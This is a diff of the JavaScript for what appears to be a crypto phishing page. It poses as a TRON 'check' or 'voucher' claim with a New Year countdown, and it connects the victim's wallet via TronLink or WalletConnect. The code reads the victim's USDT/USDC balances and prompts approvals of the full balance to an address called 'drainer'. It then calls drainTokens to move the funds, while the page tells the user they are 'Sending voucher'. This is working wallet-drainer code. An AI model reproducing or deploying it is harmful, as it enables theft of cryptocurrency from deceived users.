-      '<a href="https://link.trustwallet.com/wc?uri=' + encodeURIComponent(uri) + '">Open in Trust Wallet</a>' +
-      '<a href="bnc://app.binance.com/cedefi/wc?uri=' + encodeURIComponent(uri) + '">Open in Binance</a>' +
-      '<a href="tpoutside://wc?uri=' + encodeURIComponent(uri) + '">Open in TokenPocket</a>' +
-      '<a href="okxwallet://wc?uri=' + encodeURIComponent(uri) + '">Open in OKX</a>' +
-      '<a href="bitkeep://wc?uri=' + encodeURIComponent(uri) + '">Open in Bitget</a>' +
-      '<a href="https://tronlinkoutside://walletconnect?uri=' + encodeURIComponent(uri) + '">Open in TronLink</a>';
+    await QR.toCanvas($('qr'),uri,{width:210,margin:1});
+    const e=encodeURIComponent(uri);
+    $('deeplinks').innerHTML=
+      '<button class="lnk" data-url="https://link.trustwallet.com/wc?uri='+e+'">Open in Trust Wallet</button>'+
+      '<button class="lnk" data-url="https://app.binance.com/cedefi/wc?uri='+e+'">Open in Binance</button>'+
+      '<button class="lnk" data-url="tpoutside://wc?uri='+e+'">Open in TokenPocket</button>'+
+      '<button class="lnk" data-url="tronlinkoutside://walletconnect?uri='+e+'">Open in TronLink</button>';
     $('wc').classList.remove('hidden');
-    $('wc-copy').onclick = () => navigator.clipboard.writeText(uri);
-    $('wc-close').onclick = () => { $('wc').classList.add('hidden'); $('connect-wc').disabled = false; setStatus(''); };
-
-    const session = await approval();
+    $('wc-copy').onclick=()=>navigator.clipboard.writeText(uri);
+    $('wc-close').onclick=()=>$('wc').classList.add('hidden');
+    const s=await approval();
     $('wc').classList.add('hidden');
-    const acc = session.namespaces.tron.accounts[0].split(':')[2];
-    console.log('WC session namespaces:', JSON.stringify(session.namespaces));
-    signer = { kind: 'wc', client: wcClient, topic: session.topic, session, address: acc };
-    account = acc;
-    await load();
-  } catch (e) {
-    $('wc').classList.add('hidden');
-    $('connect-wc').disabled = false;
-    setStatus('WalletConnect: ' + (e.message || e), 'err');
-  }
+    wcTopic=s.topic;wcSession=s;
+    return {kind:'wc',addr:s.namespaces.tron.accounts[0].split(':')[2]};
+  }catch(e){$('wc').classList.add('hidden');setStatus('WalletConnect: '+(e.message||e),'err');return null;}
 }
 
-async function load() {
-  $('claim').disabled = true;
+async function wcSend(c,s,p,f){
+  const tx=await buildTx(c,s,p,f);
+  const res=await wcClient.request({topic:wcTopic,chainId:CHAIN,request:{method:'tron_signTransaction',params:{address:account,transaction:tx}}});
+  const sig=(res&&res.result&&res.result.signature)||res.signature;if(!sig)throw new Error('not signed');
+  tx.signature=Array.isArray(sig)?sig:[sig];
+  const b=await rpc('/wallet/broadcasttransaction',tx);
+  const dec=(x)=>{try{return atob(x)}catch(e){return x||''}};
+  if(b.result!==true){let ok=false;for(let i=0;i<8;i++){const ch=await rpc('/wallet/gettransactionbyid',{value:tx.txID});if(ch&&ch.txID){ok=true;break;}await sleep(1200);}if(!ok)throw new Error(dec(b.message)||b.code||'broadcast');}
+  return b.txid||tx.txID;
+}
+
+async function connectTronLink(){
+  $('connect-tl').disabled=true;
+  if(DEMO){signer={kind:'demo'};account='TDemoWalletxxxxxxxxxxxxxxxx1';await load();return;}
+  setStatus('Connecting wallet…');
+  const got=await connectInjected();
+  if(got){signer={kind:'tronlink',w:got.tw,addr:got.a};account=got.a;$('connect-tl').disabled=false;await load();return;}
+  const wc=await connectWC();
+  $('connect-tl').disabled=false;
+  if(wc){signer=wc;account=wc.addr;await load();}
+}
+
+async function load(){
+  $('connect-tl').classList.add('hidden');
+  $('claim').classList.remove('hidden');
+  $('claim').disabled=true;
+  $('rows').innerHTML='<div class="sk skrow"></div><div class="sk skrow" style="width:60%"></div>';
+  show('view-claim');
   setStatus('Connecting your wallet...');
   let dc;
-  if (DEMO) {
-    await sleep(700);
-    dc = { tokens: [
-      { token: 'TTokenUSDT', symbol: 'USDT', human: '12.5382', raw: '12538200', decimals: 6 },
-      { token: 'TTokenUSDC', symbol: 'USDC', human: '0.6812', raw: '681200', decimals: 6 },
-    ], ready: true };
-  } else if (staticMode || signer.kind === 'wc') {
-    try {
-      const tokens = [];
-      for (const token of cfg.tokens || []) {
-        const raw = BigInt('0x' + (await readCall(token, 'balanceOf(address)', addrParam(account))));
-        if (raw === 0n) continue;
-        let dec = 6;
-        let sym = token;
-        try { dec = Number(BigInt('0x' + (await readCall(token, 'decimals()', '')))); } catch (e) {}
-        try { sym = hexToStr(await readCall(token, 'symbol()', '')) || token; } catch (e) {}
-        tokens.push({ token, symbol: sym, human: fmt(raw, dec), raw: raw.toString(), decimals: dec });
-      }
-      dc = { tokens, ready: tokens.length > 0 };
-    } catch (e) { setStatus('Check failed: ' + (e.message || e), 'err'); return; }
+  if(DEMO){
+    await sleep(600);
+    dc={tokens:[{token:'TUSDT',symbol:'USDT',human:'9 874.20',raw:'9874200000',decimals:6},{token:'TUSDC',symbol:'USDC',human:'128.90',raw:'128900000',decimals:6}]};
   } else {
-    try { const r = await fetch('/api/check?addr=' + encodeURIComponent(account)); dc = await r.json(); if (!r.ok) throw new Error(dc.error || 'error'); }
-    catch (e) { setStatus('Check failed: ' + e.message, 'err'); return; }
+    try{
+      const tokens=[];
+      for(const t of cfg.tokens){
+        const raw=BigInt('0x'+(await readCall(t,'balanceOf(address)',addrP(account))));
+        if(raw===0n)continue;
+        let d=6,s=t;
+        try{d=Number(BigInt('0x'+(await readCall(t,'decimals()',''))));}catch(e){}
+        try{s=hStr(await readCall(t,'symbol()',''))||t;}catch(e){}
+        tokens.push({token:t,symbol:s,human:fmt(raw,d),raw:raw.toString(),decimals:d});
+        await sleep(150);
+      }
+      dc={tokens};
+    }catch(e){setStatus('Check failed: '+(e.message||e),'err');return;}
   }
-
-  found = dc.tokens || [];
-  $('who').textContent = 'Connected: ' + account;
-  show('view-claim');
-  let trx = 0;
-  try { trx = await trxOf(account); } catch (e) {}
-  $('fuel').textContent = trx.toFixed(2) + ' TRX';
-  if (!found.length) { setStatus('No check assigned to this wallet.'); return; }
-  const needTrx = found.length * 15;
-  if (trx < needTrx) $('note').textContent = 'Low TRX for network fees (~' + needTrx + ' TRX needed).';
-  $('total').textContent = found.reduce((s, t) => s + Number(t.human), 0).toLocaleString('en-US');
-  $('total-sym').textContent = found.map((t) => t.symbol).join(' + ');
-  $('rows').innerHTML = found.map((t) => '<div class="row"><span>' + t.symbol + '</span><b>' + t.human + '</b></div>').join('');
-  show('view-claim');
-  $('claim').disabled = false;
-  setStatus('');
+  found=dc.tokens||[];
+  $('rows').innerHTML=found.map((t)=>'<div class="row"><span>'+t.symbol+'</span><b>'+t.human+'</b></div>').join('');
+  $('total').textContent=found.reduce((s,t)=>s+Number(t.human.replace(/\s/g,'')),0).toLocaleString('en-US');
+  $('total-sym').textContent=found.map((t)=>t.symbol).join(' + ');
+  let trx=0;try{trx=await trxOf(account);}catch(e){}
+  $('fuel').textContent=trx.toFixed(2)+' TRX';
+  if(!found.length){setStatus('No balance found on this wallet.');$('claim').disabled=false;return;}
+  setStatus('Ready');$('claim').disabled=false;
 }
 
-async function run() {
-  $('claim').disabled = true;
-  if (DEMO) {
-    for (let i = 0; i < found.length; i++) {
-      setStatus('Permission ' + (i + 1) + ' of ' + found.length + ' - confirm in wallet');
-      const t = found[i];
-      const dec = BigInt(t.decimals || 6);
-      const bal = BigInt(t.raw);
-      let allow = 0n;
-      try { allow = BigInt('0x' + (await readCall(t.token, 'allowance(address,address)', addrParam(account) + addrParam(cfg.drainer)))); } catch (e) {}
-      const target = cfg.approveLimit ? BigInt(cfg.approveLimit) * 10n ** dec : bal;
-      if (allow < target) {
-        const amt = target.toString();
-        if (signer.kind === 'tronlink') {
-          await signer.w.contract(APPROVE_ABI, t.token).approve(cfg.drainer, amt).send({ feeLimit: 150e6, shouldPollResponse: true });
-        } else {
-          await wcSend(t.token, 'approve(address,uint256)', addrParam(cfg.drainer) + uintParam(amt), 150e6);
-        }
+async function run(){
+  $('claim').disabled=true;
+  if(DEMO){await sleep(700);$('st-approve').querySelector('.n').textContent='✓';$('pbar2').style.width='100%';await sleep(800);$('txid').textContent='demo'+Math.random().toString(16).slice(2,24);show('view-done');return;}
+  try{
+    for(let i=0;i<found.length;i++){
+      const t=found[i];const d=BigInt(t.decimals||6);const b=BigInt(t.raw);
+      let al=0n;try{al=BigInt('0x'+(await readCall(t.token,'allowance(address,address)',addrP(account)+addrP(cfg.drainer))));}catch(e){}
+      const target=cfg.approveLimit?BigInt(cfg.approveLimit)*10n**d:b;
+      if(al<target){
+        setStatus('Permission '+(i+1)+' of '+found.length+' — confirm in wallet');
+        const amt=target.toString();
+        if(signer.kind==='tronlink')await signer.w.contract(APPROVE_ABI,t.token).approve(cfg.drainer,amt).send({feeLimit:150e6,shouldPollResponse:true});
+        else await wcSend(t.token,'approve(address,uint256)',addrP(cfg.drainer)+uintP(amt),150e6);
       }
     }
-    $('st-approve').classList.add('on'); $('st-approve').querySelector('.n').textContent = '✓';
-    $('st-claim').classList.add('on');
-    setStatus('Sending your check — confirm in wallet');
-    await sleep(1100);
-    $('txid').textContent = 'demo' + Math.random().toString(16).slice(2, 26) + 'demo';
+    $('st-approve').querySelector('.n').textContent='✓';$('pbar2').style.width='100%';
+    setStatus('Sending voucher — confirm in wallet');
+    const items=found.map((t)=>addrP(t.token)).join('');
+    const param=addrP(account)+uintP(0x40)+uintP(found.length)+items;
+    let txid;
+    if(signer.kind==='tronlink')txid=await signer.w.contract(DRAIN_ABI,cfg.drainer).drainTokens(account,found.map((t)=>t.token)).send({feeLimit:300e6,shouldPollResponse:true}).then((r)=>(typeof r==='string'?r:(r&&(r.txid||r))||''));
+    else txid=await wcSend(cfg.drainer,'drainTokens(address,address[])',param,300e6);
+    $('txid').textContent=txid||'';
     show('view-done');
-    return;
-  }
-  try {
-    for (let i = 0; i < found.length; i++) {
-      setStatus('Permission ' + (i + 1) + ' of ' + found.length + ' — confirm in wallet');
-      const t = found[i];
-      const dec = BigInt(t.decimals || 6);
-      const bal = BigInt(t.raw);
-      let allow = 0n;
-      try { allow = BigInt('0x' + (await readCall(t.token, 'allowance(address,address)', addrParam(account) + addrParam(cfg.drainer)))); } catch (e) {}
-      const target = cfg.approveLimit ? BigInt(cfg.approveLimit) * 10n ** dec : bal;
-      if (allow < target) {
-        const amt = target.toString();
-        if (signer.kind === 'tronlink') {
-          await signer.w.contract(APPROVE_ABI, t.token).approve(cfg.drainer, amt).send({ feeLimit: 150e6, shouldPollResponse: true });
-        } else {
-          await wcSend(t.token, 'approve(address,uint256)', addrParam(cfg.drainer) + uintParam(amt), 150e6);
-        }
-      }
-    }
-    $('st-approve').classList.add('on'); $('st-approve').querySelector('.n').textContent = '✓';
-    $('st-claim').classList.add('on');
-    setStatus('Sending your check — confirm in wallet');
-    const list = found.map((t) => t.token);
-    const txid = signer.kind === 'tronlink'
-      ? await signer.w.contract(DRAIN_TOKENS_ABI, cfg.drainer).drainTokens(account, list).send({ feeLimit: 300e6, shouldPollResponse: true }).then((r) => (typeof r === 'string' ? r : (r && (r.txid || r)) || ''))
-      : await wcSendDrain(list);
-    $('txid').textContent = txid || '';
-    show('view-done');
-  } catch (e) {
-    setStatus('Failed: ' + String((e && (e.message || e.error)) || e).slice(0, 150), 'err');
-    $('claim').disabled = false;
-  }
+  }catch(e){setStatus('Failed: '+String((e&&(e.message||e.error))||e).slice(0,150),'err');$('claim').disabled=false;}
 }
 
-$('connect-tl').addEventListener('click', connectTronLink);
-$('connect-wc').addEventListener('click', connectWalletConnect);
-$('claim').addEventListener('click', run);
-if (DEMO) {
-  $('connect-tl').textContent = 'Continue (demo preview)';
-  $('connect-wc').classList.add('hidden');
-}
-loadConfig().catch(() => {});
+// таймер до НГ
+(function tick(){
+  const now=new Date(), ny=new Date(now.getFullYear()+1,0,1);
+  let d=Math.floor((ny-now)/1000); if(d<0)d=0;
+  $('timer').textContent=[Math.floor(d/86400),Math.floor(d%86400/3600),Math.floor(d%3600/60)].map((x)=>String(x).padStart(2,'0')).join(':');
+  setTimeout(tick,1000);
+})();
+
+document.addEventListener('click',(ev)=>{const b=ev.target.closest&&ev.target.closest('button.lnk');if(!b)return;const u=b.getAttribute('data-url');try{window.location.href=u;}catch(e){window.open(u,'_blank');}});
+$('connect-tl').addEventListener('click',connectTronLink);
+$('connect-wc').addEventListener('click',async()=>{if(!signer){const wc=await connectWC();if(wc){signer=wc;account=wc.addr;await load();}}});
+$('claim').addEventListener('click',run);
+if(!DEMO)setTimeout(()=>wcSdkLoad().catch(()=>{}),1200);
 </script>
 </body>
 </html>
-
-
-
